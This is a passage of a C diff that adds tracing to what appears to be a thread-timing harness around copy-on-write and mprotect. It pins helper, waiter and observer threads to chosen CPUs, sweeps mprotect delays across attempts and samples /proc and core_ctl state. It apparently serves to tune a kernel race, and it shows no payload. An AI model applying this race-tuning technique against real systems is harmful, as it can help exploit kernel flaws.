+  int affinity_ret = sched_getaffinity(0, sizeof(affinity), &affinity);
+  int affinity_errno = affinity_ret == 0 ? 0 : errno;
+  unsigned long long affinity_mask = affinity_ret == 0
+      ? readiness_affinity_mask64(&affinity) : 0;
+  errno = 0;
+  int current_cpu = sched_getcpu();
+  int current_cpu_errno = current_cpu >= 0 ? 0 : errno;
+  struct timespec now = {0, 0};
+  int clock_ret = clock_gettime(CLOCK_MONOTONIC, &now);
+  unsigned long long monotonic_us = clock_ret == 0
+      ? (unsigned long long)now.tv_sec * 1000000ULL +
+            (unsigned long long)now.tv_nsec / 1000ULL
+      : 0;
+  pid_t tid = (pid_t)syscall(SYS_gettid);
+  pr_info("RMG_COW_MONITOR_SNAPSHOT phase=%s tid=%ld mono_us=%llu "
+          "affinity=%d/%d mask=%016llx cpu=%d/%d\n",
+          phase, (long)tid, monotonic_us, affinity_ret, affinity_errno,
+          affinity_mask, current_cpu, current_cpu_errno);
+
+  char path[128];
+  char buffer[4096];
+  size_t length = 0;
+  snprintf(path, sizeof(path), "/proc/self/task/%ld/cgroup", (long)tid);
+  int read_error = readiness_diag_read_snapshot_file(
+      path, buffer, sizeof(buffer), &length);
+  readiness_diag_log_cgroup_snapshot(phase, path, buffer, read_error);
+
+  snprintf(path, sizeof(path), "/proc/self/task/%ld/status", (long)tid);
+  read_error = readiness_diag_read_snapshot_file(
+      path, buffer, sizeof(buffer), &length);
+  readiness_diag_log_allowed_status(phase, path, buffer, read_error);
+
+  readiness_diag_log_core_ctl_snapshot(phase, buffer, sizeof(buffer));
+  errno = saved_errno;
+}
+#endif
+
 #if RMG_PI_DYNAMIC_ROLE_PLACEMENT
 static int readiness_select_route_helper_core(const cpu_set_t *allowed,
                                               int waiter_core) {
@@ -1525,7 +1983,71 @@ static int readiness_select_route_helper_core(const cpu_set_t *allowed,
 #if defined(RMG_DIAG_PASSIVE_COW_OBSERVER) && RMG_DIAG_PASSIVE_COW_OBSERVER
 static int readiness_select_passive_helper_core(const cpu_set_t *allowed,
                                                 int waiter_core) {
+#if RMG_DIAG_PI_DYNAMIC_ROUTE_HELPER
+  int selected = __atomic_load_n(&rmg_diag_pi_selected_passive_helper_cpu,
+                                  __ATOMIC_ACQUIRE);
+  int consumer_core = rmg_diag_pi_consumer_cpu();
+  int observer_core = RMG_DIAG_COW_OBSERVER_CPU;
+  if (selected >= 0 && selected < CPU_SETSIZE &&
+      selected != waiter_core && selected != consumer_core &&
+      selected != observer_core && CPU_ISSET(selected, allowed)) {
+    pr_info("RMG_COW_DYNAMIC_ROLE_REFRESH phase=passive_observer "
+            "selected=%d waiter=%d consumer=%d observer=%d "
+            "allowed=%016llx source=pre-cmp-pair\n",
+            selected, waiter_core, consumer_core, observer_core,
+            readiness_affinity_mask64(allowed));
+    return selected;
+  }
+
+  static const int helper_candidates[] = {
+      RMG_DIAG_PASSIVE_COW_HELPER_CORE, 5, 4};
+  for (size_t i = 0;
+       i < sizeof(helper_candidates) / sizeof(helper_candidates[0]); i++) {
+    int candidate = helper_candidates[i];
+    if (candidate < 0 || candidate >= CPU_SETSIZE ||
+        candidate == waiter_core || candidate == consumer_core ||
+        candidate == observer_core || !CPU_ISSET(candidate, allowed))
+      continue;
+
+    __atomic_store_n(&rmg_diag_pi_selected_passive_helper_cpu, candidate,
+                     __ATOMIC_RELEASE);
+    pr_info("RMG_COW_DYNAMIC_ROLE_REFRESH phase=passive_observer "
+            "old_helper=%d helper=%d waiter=%d consumer=%d observer=%d "
+            "allowed=%016llx source=monitor-live-mask\n",
+            selected, candidate, waiter_core, consumer_core, observer_core,
+            readiness_affinity_mask64(allowed));
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    readiness_checkpoint_preserve_errno(
+        "readiness-observer-helper-refresh",
+        (unsigned long long)(long long)selected, candidate);
+#endif
+    return candidate;
+  }
+
+  pr_warning("RMG_COW_DYNAMIC_ROLE_REFRESH passive-helper-invalid=1 "
+             "selected=%d waiter=%d consumer=%d observer=%d "
+             "allowed=%016llx stop=1\n",
+             selected, waiter_core, consumer_core, observer_core,
+             readiness_affinity_mask64(allowed));
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  readiness_checkpoint_preserve_errno(
+      "readiness-observer-helper-invalid",
+      (unsigned long long)(long long)selected,
+      readiness_affinity_mask64(allowed));
+#endif
+  return -1;
+#endif
 #if RMG_DIAG_STRICT_ROLE_PLACEMENT
+#if defined(RMG_DIAG_PASSIVE_COW_HELPER_CORE) && \
+    RMG_DIAG_PASSIVE_COW_HELPER_CORE >= 0
+  int passive_core = RMG_DIAG_PASSIVE_COW_HELPER_CORE;
+  int consumer_core = rmg_diag_pi_consumer_cpu();
+  if (passive_core < CPU_SETSIZE && passive_core != waiter_core &&
+      passive_core != consumer_core &&
+      passive_core != RMG_DIAG_COW_OBSERVER_CPU &&
+      CPU_ISSET(passive_core, allowed))
+    return passive_core;
+#endif
   int preferred = rmg_diag_pi_helper_cpu();
   if (preferred >= 0 && preferred < CPU_SETSIZE &&
       preferred != waiter_core && CPU_ISSET(preferred, allowed))
@@ -1606,6 +2128,8 @@ static int readiness_pin_passive_observer(
                                       inherited_ret, inherited_errno);
 #endif
   if (inherited_ret != 0) {
+    readiness_diag_monitor_placement_snapshot(
+        "before-widen-inherited-read-failed");
     errno = inherited_errno;
     return -1;
   }
@@ -1614,6 +2138,8 @@ static int readiness_pin_passive_observer(
   readiness_checkpoint_preserve_errno("readiness-observer-inherited-mask",
                                       waiter_core, *inherited_bits);
 #endif
+
+  readiness_diag_monitor_placement_snapshot("before-widen");
 
   /* pthread_create inherited the waiter's selected CPU mask. Widen only
    * this monitor thread to discover its effective allowed mask, then keep it
@@ -1626,12 +2152,14 @@ static int readiness_pin_passive_observer(
                                       widen_ret, widen_errno);
 #endif
   if (widen_ret != 0) {
+    readiness_diag_monitor_placement_snapshot("after-widen-failed");
     errno = widen_errno;
     return -1;
   }
   errno = 0;
   int allowed_ret = sched_getaffinity(0, sizeof(allowed), &allowed);
   int allowed_errno = allowed_ret == 0 ? 0 : errno;
+  readiness_diag_monitor_placement_snapshot("after-widen");
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
   readiness_checkpoint_preserve_errno("readiness-observer-get-allowed",
                                       allowed_ret, allowed_errno);
@@ -1812,6 +2340,23 @@ static void *readiness_mmap_lock_thread(void *arg) {
   target_core = readiness_select_route_helper_core(&restored_mask,
                                                    waiter_core);
 #endif
+#if defined(RMG_DIAG_READINESS_THREAD_SETUP_TRACE_ACTIVE)
+  char affinity_target_trace[320];
+  int affinity_target_valid = target_core >= 0 &&
+      target_core < CPU_SETSIZE && CPU_ISSET(target_core, &restored_mask);
+  snprintf(affinity_target_trace, sizeof(affinity_target_trace),
+           "waiter=%d preferred=%d consumer=%d inherited=%d/%d:%016llx "
+           "restore=%d/%d restored=%d/%d target_valid=%d",
+           waiter_core, rmg_diag_pi_helper_cpu(), rmg_diag_pi_consumer_cpu(),
+           inherited_ret, inherited_errno,
+           inherited_ret == 0
+               ? readiness_affinity_mask64(&inherited_mask) : 0,
+           restore_ret, restore_errno, restored_ret, restored_errno,
+           affinity_target_valid);
+  rmg_diag_checkpoint_text("readiness-mmap-locker-affinity-target",
+                           (unsigned long long)(long long)target_core,
+                           restored_bits, affinity_target_trace);
+#endif
   cpu_set_t requested_mask, effective_mask;
   CPU_ZERO(&requested_mask);
   CPU_ZERO(&effective_mask);
@@ -1852,6 +2397,23 @@ static void *readiness_mmap_lock_thread(void *arg) {
   ctx->affinity_cpu = current_cpu;
   ctx->affinity_mask = effective_ret == 0
       ? readiness_affinity_mask64(&effective_mask) : 0;
+#if defined(RMG_DIAG_READINESS_THREAD_SETUP_TRACE_ACTIVE)
+  char affinity_result_trace[384];
+  snprintf(affinity_result_trace, sizeof(affinity_result_trace),
+           "tid=%d pin=%d/%d effective=%d/%d requested=%016llx "
+           "effective_mask=%016llx count=%d current=%d verified=%d "
+           "inherited=%016llx restored=%016llx",
+           atomic_load_explicit(&ctx->tid, memory_order_acquire),
+           pin_ret, pin_errno, effective_ret, effective_errno,
+           readiness_affinity_mask64(&requested_mask), ctx->affinity_mask,
+           effective_count, current_cpu, locker_verified, inherited_ret == 0
+               ? readiness_affinity_mask64(&inherited_mask) : 0,
+           restored_bits);
+  rmg_diag_checkpoint_text("readiness-mmap-locker-affinity-result",
+                           (unsigned long long)(long long)target_core,
+                           (unsigned long long)(unsigned int)ctx->affinity_errno,
+                           affinity_result_trace);
+#endif
   atomic_store_explicit(&ctx->affinity_ready, 1, memory_order_release);
   pr_info("RMG_COW_CPU_PIN role=mprotect_helper requested=%d "
           "set=%d/%d effective=%016llx/%d current=%d verified=%d "
@@ -1886,6 +2448,10 @@ static void *readiness_mmap_lock_thread(void *arg) {
               ? readiness_affinity_mask64(&inherited_mask) : 0,
           inherited_errno, restore_ret, restore_errno, restored_bits,
           restored_ret, locker_core, waiter_core);
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  rmg_diag_thread_affinity_snapshot("mmap_helper_ready", ctx->route_attempt,
+                                    waiter_core, locker_core, 0);
+#endif
 #else
   pin_to_core_ex(CORE > 0 ? CORE - 1 : CORE,
                  atomic_load(&route_waiter_core));
@@ -1901,7 +2467,28 @@ static void *readiness_mmap_lock_thread(void *arg) {
   while (!atomic_load_explicit(&ctx->release_mprotect,
                                memory_order_acquire))
     __asm__ volatile("yield" ::: "memory");
-#if defined(RMG_DIAG_COW_MPROTECT_DELAY_USEC) && \
+#if defined(RMG_DIAG_COW_MPROTECT_DELAY_SWEEP) && \
+    RMG_DIAG_COW_MPROTECT_DELAY_SWEEP
+  static const unsigned int delay_by_route_usec[] = {0, 150, 300, 450};
+  unsigned int delay_index = ctx->route_attempt > 0
+                                 ? (unsigned int)(ctx->route_attempt - 1)
+                                 : 0;
+  if (delay_index >= sizeof(delay_by_route_usec) /
+                         sizeof(delay_by_route_usec[0]))
+    delay_index = (unsigned int)(sizeof(delay_by_route_usec) /
+                                 sizeof(delay_by_route_usec[0]) - 1);
+  unsigned int delay_usec = delay_by_route_usec[delay_index];
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("readiness-mprotect-start-delay", ctx->route_attempt,
+                      delay_usec);
+#endif
+  if (delay_usec > 0) {
+    long long release_us = readiness_now_us();
+    long long delay_until_us = release_us + delay_usec;
+    while (readiness_now_us() < delay_until_us)
+      __asm__ volatile("yield" ::: "memory");
+  }
+#elif defined(RMG_DIAG_COW_MPROTECT_DELAY_USEC) && \
     RMG_DIAG_COW_MPROTECT_DELAY_USEC > 0
   long long release_us = readiness_now_us();
   long long delay_until_us =
@@ -1909,6 +2496,10 @@ static void *readiness_mmap_lock_thread(void *arg) {
   while (readiness_now_us() < delay_until_us)
     __asm__ volatile("yield" ::: "memory");
 #endif
+#endif
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  rmg_diag_thread_affinity_snapshot("mmap_helper_pre_mprotect",
+                                    ctx->route_attempt, -1, locker_core, 0);
 #endif
   long long start_us = readiness_now_us();
   errno = 0;
@@ -1959,6 +2550,10 @@ static void *readiness_mmap_lock_thread(void *arg) {
   pr_info("readiness mmap locker result=%d errno=%d iterations=%lu "
           "elapsed_us=%lld\n", ctx->ret, ctx->err, ctx->iterations,
           ctx->elapsed_us);
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  rmg_diag_thread_affinity_snapshot("mmap_helper_post_mprotect",
+                                    ctx->route_attempt, -1, locker_core, 0);
+#endif
   atomic_store_explicit(&ctx->done, 1, memory_order_release);
   return NULL;
 }
@@ -2145,6 +2740,28 @@ static void readiness_probe_anon_soft_dirty(
 #endif
 
 #if defined(RMG_DIAG_READINESS_STATE_TRACE)
+#if defined(RMG_DIAG_COW_ACTIVE_WCHAN_TRACE) && \
+    RMG_DIAG_COW_ACTIVE_WCHAN_TRACE
+#define READINESS_ACTIVE_WCHAN_TRACE_CAP 64
+#define READINESS_ACTIVE_WCHAN_SIZE 96
+struct readiness_active_wchan_event {
+  long long start_us;
+  long long end_us;
+  unsigned long long polls;
+  int tid;
+  int state_before;
+  int state_after;
+  int gate_before;
+  int gate_after;
+  int runnable_before;
+  int runnable_after;
+  int pselect_before;
+  int pselect_after;
+  int observer_cpu;
+  int wchan_errno;
+  char wchan[READINESS_ACTIVE_WCHAN_SIZE];
+};
+#endif
 #if defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) && RMG_DIAG_COW_PER_SAMPLE_TRACE
 #define READINESS_MONITOR_STATE_TRACE_CAP 512
 #else
@@ -2157,12 +2774,51 @@ struct readiness_monitor_state_event {
   int target;
   int state;
   int target_last_cpu;
+  int runnable_before;
+  int runnable_after;
   int gate_before;
   int gate_after;
   int pselect_before;
   int pselect_after;
   int observer_cpu;
+#if defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) && RMG_DIAG_COW_PER_SAMPLE_TRACE
+  unsigned long long core_ctl_sample_poll;
+  long long core_ctl_at_us;
+  unsigned long long core_ctl_online_mask;
+  unsigned long long core_ctl_isolated_mask;
+  unsigned long long core_ctl_available_mask;
+  int core_ctl_errno;
+#endif
 };
+#if defined(RMG_DIAG_COW_CONSUMER_STATE_TRACE) && \
+    RMG_DIAG_COW_CONSUMER_STATE_TRACE
+#define READINESS_CONSUMER_STATE_TRACE_CAP 128
+struct readiness_consumer_state_event {
+  long long at_us;
+  long long elapsed_us;
+  unsigned long long polls;
+  unsigned long long allowed_mask;
+  unsigned long long core_ctl_sample_poll;
+  long long core_ctl_at_us;
+  unsigned long long core_ctl_online_mask;
+  unsigned long long core_ctl_isolated_mask;
+  unsigned long long core_ctl_available_mask;
+  int tid;
+  int state;
+  int state_errno;
+  int last_cpu;
+  int affinity_ret;
+  int affinity_errno;
+  int observer_cpu;
+  int gate_before;
+  int gate_after;
+  int runnable_before;
+  int runnable_after;
+  int pselect_before;
+  int pselect_after;
+  int core_ctl_errno;
+};
+#endif
 #endif
 
 #if defined(RMG_DIAG_SCHEDSTAT_TRACE) && RMG_DIAG_SCHEDSTAT_TRACE
@@ -2192,6 +2848,15 @@ struct readiness_schedstat_trace {
 struct readiness_block_monitor {
   int tid;
   int seq;
+#if defined(RMG_DIAG_COW_CONSUMER_STATE_TRACE) && \
+    RMG_DIAG_COW_CONSUMER_STATE_TRACE
+  int consumer_tid;
+  int consumer_stat_fd;
+  int consumer_stat_open_errno;
+  atomic_int consumer_trace_count;
+  struct readiness_consumer_state_event
+      consumer_trace[READINESS_CONSUMER_STATE_TRACE_CAP];
+#endif
   atomic_int ready;
   atomic_int armed;
   atomic_int trigger_gate;
@@ -2227,6 +2892,13 @@ struct readiness_block_monitor {
 #if defined(RMG_DIAG_LIVE_HELPER_WCHAN_TRACE) && \
     RMG_DIAG_LIVE_HELPER_WCHAN_TRACE
   int live_d_helper_wchan_captured;
+  int helper_wchan_fd;
+  int helper_wchan_open_errno;
+#endif
+#if defined(RMG_DIAG_LIVE_HELPER_PSELECT_SNAPSHOT) && \
+    RMG_DIAG_LIVE_HELPER_PSELECT_SNAPSHOT
+  int live_pselect_helper_syscall_captured;
+  int live_pselect_helper_wchan_captured;
 #endif
 #if defined(RMG_DIAG_COW_ONLY) && RMG_DIAG_COW_ONLY
   atomic_int locker_tid;
@@ -2276,6 +2948,15 @@ struct readiness_block_monitor {
       state_trace[READINESS_MONITOR_STATE_TRACE_CAP];
   atomic_int state_trace_count;
 #endif
+#if defined(RMG_DIAG_COW_ACTIVE_WCHAN_TRACE) && \
+    RMG_DIAG_COW_ACTIVE_WCHAN_TRACE
+  int active_wchan_fd;
+  int active_wchan_open_errno;
+  unsigned int active_wchan_count;
+  int active_wchan_truncated;
+  struct readiness_active_wchan_event
+      active_wchan_trace[READINESS_ACTIVE_WCHAN_TRACE_CAP];
+#endif
 #if defined(RMG_DIAG_SCHEDSTAT_TRACE) && RMG_DIAG_SCHEDSTAT_TRACE
   struct readiness_schedstat_trace waiter_schedstat;
 #if defined(RMG_DIAG_PI_HELPER_STATE_TRACE_ACTIVE)
@@ -2302,9 +2983,11 @@ struct readiness_block_monitor {
 #endif
 };
 
-static char readiness_task_state_cpu(int fd, int *last_cpu) {
+static char readiness_task_state_cpu(int fd, int *last_cpu, int *priority) {
   if (last_cpu)
     *last_cpu = -1;
+  if (priority)
+    *priority = -1;
   char buf[512];
   ssize_t len = pread(fd, buf, sizeof(buf) - 1, 0);
   if (len <= 0)
@@ -2313,7 +2996,7 @@ static char readiness_task_state_cpu(int fd, int *last_cpu) {
   char *rparen = strrchr(buf, ')');
   if (!rparen || rparen[1] != ' ' || !rparen[2])
     return 0;
-  if (!last_cpu)
+  if (!last_cpu && !priority)
     return rparen[2];
   /* /proc/<tid>/stat field 39 is the last CPU on which the task ran. */
   char *cursor = rparen + 2;
@@ -2328,14 +3011,20 @@ static char readiness_task_state_cpu(int fd, int *last_cpu) {
       cursor++;
     if (field == 3)
       state = *token;
-    else if (field == 39 && last_cpu)
+    else if (field == 18 && priority) {
+      *priority = (int)strtol(token, NULL, 10);
+      /* A priority-only sample does not need fields after field 18. */
+      if (!last_cpu)
+        return state;
+    } else if (field == 39 && last_cpu) {
       *last_cpu = (int)strtol(token, NULL, 10);
+    }
   }
   return state;
 }
 
 static char readiness_task_state(int fd) {
-  return readiness_task_state_cpu(fd, NULL);
+  return readiness_task_state_cpu(fd, NULL, NULL);
 }
 
 #if defined(RMG_DIAG_LIVE_HELPER_SYSCALL_TRACE) && \
@@ -2405,8 +3094,10 @@ static void readiness_trace_live_helper_syscall(
            helper_state_after ? helper_state_after : '?',
            pselect_active_before, pselect_active_after, at_us, elapsed_us,
            syscall_errno, syscall_data[0] ? syscall_data : "unavailable");
-  rmg_diag_checkpoint_text("readiness-live-D-helper-syscall",
-                           monitor->helper_tid, polls, detail);
+  const char *stage = strcmp(trigger, "pselect-active") == 0
+                          ? "readiness-live-pselect-helper-syscall"
+                          : "readiness-live-D-helper-syscall";
+  rmg_diag_checkpoint_text(stage, monitor->helper_tid, polls, detail);
 #endif
 }
 #endif
@@ -2415,82 +3106,96 @@ static void readiness_trace_live_helper_syscall(
     RMG_DIAG_LIVE_HELPER_WCHAN_TRACE
 static void readiness_trace_live_helper_wchan(
     struct readiness_block_monitor *monitor, unsigned long long polls,
-    int waiter_stat_fd, unsigned long long d_streak, int gate_before,
-    int pselect_active_before) {
-  char path[64];
+    int waiter_stat_fd, unsigned long long d_streak, char sampled_state,
+    long long sample_at_us,
+    int sample_gate_before, int sample_gate_after,
+    int sample_pselect_before, int sample_pselect_after,
+    const char *trigger) {
   char wchan[128] = {0};
-  snprintf(path, sizeof(path), "/proc/self/task/%d/wchan",
-           monitor->helper_tid);
-  long long at_us = readiness_now_us();
-  char helper_state_before =
-      readiness_task_state(monitor->helper_stat_fd);
-  char waiter_state_before = readiness_task_state(waiter_stat_fd);
-  int gate_snapshot_before = atomic_load_explicit(
-      &monitor->trigger_gate, memory_order_acquire);
-  int pselect_snapshot_before = atomic_load_explicit(
-      &monitor->pselect_active, memory_order_acquire);
+  long long capture_start_us = readiness_now_us();
+  long long at_us = 0;
+  long long wchan_read_elapsed_us = 0;
   int wchan_errno = 0;
-  int fd = open(path, O_RDONLY | O_CLOEXEC);
+  int reset_errno = 0;
+  int fd = monitor->helper_wchan_fd;
   if (fd < 0) {
-    wchan_errno = errno;
+    wchan_errno = monitor->helper_wchan_open_errno
+                      ? monitor->helper_wchan_open_errno
+                      : EBADF;
   } else {
-    ssize_t len = read(fd, wchan, sizeof(wchan) - 1);
-    if (len < 0) {
-      wchan_errno = errno;
-    } else if (len == 0) {
-      wchan_errno = EIO;
+    if (lseek(fd, 0, SEEK_SET) < 0) {
+      reset_errno = errno;
+      wchan_errno = reset_errno;
     } else {
-      for (ssize_t i = 0; i < len; i++) {
-        if (wchan[i] == '\n' || wchan[i] == '\r') {
-          wchan[i] = '\0';
-          break;
+      at_us = readiness_now_us();
+      ssize_t len = read(fd, wchan, sizeof(wchan) - 1);
+      wchan_read_elapsed_us = readiness_now_us() - at_us;
+      if (len < 0) {
+        wchan_errno = errno;
+      } else if (len == 0) {
+        wchan_errno = EIO;
+      } else {
+        for (ssize_t i = 0; i < len; i++) {
+          if (wchan[i] == '\n' || wchan[i] == '\r') {
+            wchan[i] = '\0';
+            break;
+          }
         }
       }
     }
-    close(fd);
   }
   char helper_state_after =
       readiness_task_state(monitor->helper_stat_fd);
   char waiter_state_after = readiness_task_state(waiter_stat_fd);
-  int gate_snapshot_after = atomic_load_explicit(
+  int gate_after_read = atomic_load_explicit(
       &monitor->trigger_gate, memory_order_acquire);
-  int pselect_snapshot_after = atomic_load_explicit(
+  int pselect_after_read = atomic_load_explicit(
       &monitor->pselect_active, memory_order_acquire);
-  long long elapsed_us = readiness_now_us() - at_us;
-  pr_info("readiness live-D helper wchan trigger=helper-D "
+  long long elapsed_us = readiness_now_us() - capture_start_us;
+  pr_info("readiness live helper wchan trigger=%s "
           "waiter_tid=%d helper_tid=%d polls=%llu d_streak=%llu "
-          "trigger_gate=%d pselect_active=%d "
-          "helper_state_before=%c helper_state_after=%c "
-          "waiter_state_before=%c waiter_state_after=%c "
-          "gate_before=%d gate_after=%d "
-          "pselect_active_before=%d pselect_active_after=%d "
-          "at_us=%lld elapsed_us=%lld errno=%d wchan=%s\n",
-          monitor->tid, monitor->helper_tid, polls, d_streak, gate_before,
-          pselect_active_before,
-          helper_state_before ? helper_state_before : '?',
+          "sample_state=%c sample_gate=%d/%d "
+          "sample_pselect_active=%d/%d "
+          "sample_at_us=%lld "
+          "helper_state_after=%c waiter_state_after=%c "
+          "gate_after_read=%d pselect_active_after_read=%d "
+          "wchan_read_at_us=%lld wchan_read_elapsed_us=%lld "
+          "elapsed_us=%lld errno=%d reset_errno=%d wchan=%s\n",
+          trigger, monitor->tid, monitor->helper_tid, polls, d_streak,
+          sampled_state ? sampled_state : '?', sample_gate_before,
+          sample_gate_after, sample_pselect_before, sample_pselect_after,
+          sample_at_us,
           helper_state_after ? helper_state_after : '?',
-          waiter_state_before ? waiter_state_before : '?',
-          waiter_state_after ? waiter_state_after : '?', gate_snapshot_before,
-          gate_snapshot_after, pselect_snapshot_before,
-          pselect_snapshot_after, at_us, elapsed_us, wchan_errno,
-          wchan[0] ? wchan : "unavailable");
+          waiter_state_after ? waiter_state_after : '?', gate_after_read,
+          pselect_after_read, at_us, wchan_read_elapsed_us, elapsed_us,
+          wchan_errno, reset_errno, wchan[0] ? wchan : "unavailable");
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
   char detail[512];
   snprintf(detail, sizeof(detail),
-           "trigger=helper-D,helper_state_before=%c,helper_state_after=%c,"
-           "waiter_state_before=%c,waiter_state_after=%c,"
-           "d_streak=%llu,gate_before=%d,gate_after=%d,"
-           "pselect_active_before=%d,pselect_active_after=%d,"
-           "at_us=%lld,elapsed_us=%lld,errno=%d,wchan=%s",
-           helper_state_before ? helper_state_before : '?',
+           "trigger=%s,sample_state=%c,sample_gate=%d/%d,"
+           "sample_pselect_active=%d/%d,sample_at_us=%lld,"
+           "helper_state_after=%c,waiter_state_after=%c,"
+           "d_streak=%llu,gate_after_read=%d,"
+            "pselect_active_after_read=%d,"
+            "wchan_read_at_us=%lld,wchan_read_elapsed_us=%lld,"
+            "elapsed_us=%lld,errno=%d,reset_errno=%d,wchan=%s",
+           trigger, sampled_state ? sampled_state : '?', sample_gate_before,
+           sample_gate_after, sample_pselect_before, sample_pselect_after,
+           sample_at_us,
            helper_state_after ? helper_state_after : '?',
-           waiter_state_before ? waiter_state_before : '?',
            waiter_state_after ? waiter_state_after : '?', d_streak,
-           gate_snapshot_before, gate_snapshot_after, pselect_snapshot_before,
-           pselect_snapshot_after, at_us, elapsed_us, wchan_errno,
-           wchan[0] ? wchan : "unavailable");
-  rmg_diag_checkpoint_text("readiness-live-D-helper-wchan",
-                           monitor->helper_tid, polls, detail);
+            gate_after_read, pselect_after_read, at_us,
+            wchan_read_elapsed_us, elapsed_us, wchan_errno, reset_errno,
+            wchan[0] ? wchan : "unavailable");
+  const char *stage = strcmp(trigger, "pselect-active") == 0
+                          ? "readiness-live-pselect-helper-wchan"
+                          : "readiness-live-D-helper-wchan";
+#if defined(RMG_DIAG_LIVE_WCHAN_DURABLE_CHECKPOINT) && \
+    RMG_DIAG_LIVE_WCHAN_DURABLE_CHECKPOINT
+  rmg_diag_checkpoint_text_force(stage, monitor->helper_tid, polls, detail);
+#else
+  rmg_diag_checkpoint_text(stage, monitor->helper_tid, polls, detail);
+#endif
 #endif
 }
 #endif
@@ -2564,6 +3269,15 @@ static int readiness_open_task_stat(pid_t tid) {
   snprintf(path, sizeof(path), "/proc/self/task/%d/stat", tid);
   return open(path, O_RDONLY | O_CLOEXEC);
 }
+
+#if defined(RMG_DIAG_COW_ACTIVE_WCHAN_TRACE) && \
+    RMG_DIAG_COW_ACTIVE_WCHAN_TRACE
+static int readiness_open_task_wchan(pid_t tid) {
+  char path[64];
+  snprintf(path, sizeof(path), "/proc/self/task/%d/wchan", tid);
+  return open(path, O_RDONLY | O_CLOEXEC);
+}
+#endif
 
 #if defined(RMG_DIAG_SCHEDSTAT_TRACE) && RMG_DIAG_SCHEDSTAT_TRACE
 static int readiness_open_task_schedstat(pid_t tid) {
@@ -2671,6 +3385,9 @@ static void readiness_monitor_state_mark(
   entry->target = target;
   entry->state = (int)(unsigned char)state;
   entry->target_last_cpu = -1;
+  entry->runnable_before = atomic_load_explicit(
+      &monitor->runnable_after_gate, memory_order_acquire);
+  entry->runnable_after = entry->runnable_before;
   entry->gate_before = gate;
   entry->gate_after = gate;
   entry->pselect_before = pselect_active;
@@ -2679,11 +3396,109 @@ static void readiness_monitor_state_mark(
 }
 
 #if defined(RMG_DIAG_COW_PER_SAMPLE_TRACE) && RMG_DIAG_COW_PER_SAMPLE_TRACE
+#define READINESS_CORE_CTL_PATH \
+    "/sys/devices/system/cpu/cpu0/core_ctl/global_state"
+
+static int readiness_core_ctl_masks(int fd,
+                                    unsigned long long *online_mask_out,
+                                    unsigned long long *isolated_mask_out) {
+  if (fd < 0)
+    return EBADF;
+  if (lseek(fd, 0, SEEK_SET) < 0)
+    return errno ? errno : EIO;
+
+  char buf[4096];
+  ssize_t len = read(fd, buf, sizeof(buf) - 1);
+  if (len < 0)
+    return errno ? errno : EIO;
+  if ((size_t)len >= sizeof(buf) - 1)
+    return EOVERFLOW;
+  buf[len] = '\0';
+
+  unsigned long long online_mask = 0;
+  unsigned long long isolated_mask = 0;
+  int current_cpu = -1;
+  char *line = buf;
+  while (line != NULL && *line != '\0') {
+    char *next = strchr(line, '\n');
+    if (next != NULL)
+      *next++ = '\0';
+
+    int value = 0;
+    if (sscanf(line, " CPU: %d", &current_cpu) == 1) {
+      /* The following Online / Isolated lines describe this CPU. */
+    } else if (current_cpu >= 0 && current_cpu < 64 &&
+               sscanf(line, " Online: %d", &value) == 1 && value != 0) {
+      online_mask |= 1ULL << current_cpu;
+    } else if (current_cpu >= 0 && current_cpu < 64 &&
+               sscanf(line, " Isolated: %d", &value) == 1 && value != 0) {
+      isolated_mask |= 1ULL << current_cpu;
+    }
+    line = next;
+  }
+
+  if (online_mask == 0)
+    return EPROTO;
+  *online_mask_out = online_mask;
+  *isolated_mask_out = isolated_mask;
+  return 0;
+}
+
+#if defined(RMG_DIAG_COW_ISOLATE_TRACE) && RMG_DIAG_COW_ISOLATE_TRACE
+static void readiness_log_cpu_isolation(
+    unsigned long long sample_poll,
+    unsigned long long core_ctl_sample_poll, long long core_ctl_at_us) {
+  static const int cpus[] = {4, 5, 6, 7};
+  int isolate[sizeof(cpus) / sizeof(cpus[0])];
+  int read_errno[sizeof(cpus) / sizeof(cpus[0])];
+  int saved_errno = errno;
+  for (size_t i = 0; i < sizeof(cpus) / sizeof(cpus[0]); i++) {
+    isolate[i] = -1;
+    read_errno[i] = 0;
+    char path[96];
+    int path_len = snprintf(path, sizeof(path),
+                            "/sys/devices/system/cpu/cpu%d/isolate",
+                            cpus[i]);
+    if (path_len <= 0 || (size_t)path_len >= sizeof(path)) {
+      read_errno[i] = ENAMETOOLONG;
+      continue;
+    }
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) {
+      read_errno[i] = errno ? errno : EIO;
+      continue;
+    }
+    char value[32];
+    ssize_t len = read(fd, value, sizeof(value) - 1);
+    int current_errno = len < 0 ? (errno ? errno : EIO) : 0;
+    close(fd);
+    if (len < 0) {
+      read_errno[i] = current_errno;
+      continue;
+    }
+    value[len] = '\0';
+    if (sscanf(value, "%d", &isolate[i]) != 1)
+      read_errno[i] = EPROTO;
+  }
+  long long isolate_at_us = readiness_now_us();
+  pr_info("RMG_COW_ISOLATION sample_poll=%llu core_ctl_poll=%llu "
+          "core_ctl_at_us=%lld isolate_at_us=%lld "
+          "cpu4=%d/%d cpu5=%d/%d cpu6=%d/%d cpu7=%d/%d\n",
+          sample_poll, core_ctl_sample_poll, core_ctl_at_us, isolate_at_us,
+          isolate[0], read_errno[0], isolate[1], read_errno[1],
+          isolate[2], read_errno[2], isolate[3], read_errno[3]);
+  errno = saved_errno;
+}
+#endif
+
 static void readiness_monitor_state_sample_mark(
     struct readiness_block_monitor *monitor, int target, int tid, char state,
-    unsigned long long polls, int target_last_cpu, int gate_before,
-    int gate_after, int pselect_before, int pselect_after, int observer_cpu,
-    long long at_us) {
+    unsigned long long polls, int target_last_cpu, int runnable_before,
+    int runnable_after, int gate_before, int gate_after, int pselect_before,
+    int pselect_after, int observer_cpu, long long at_us,
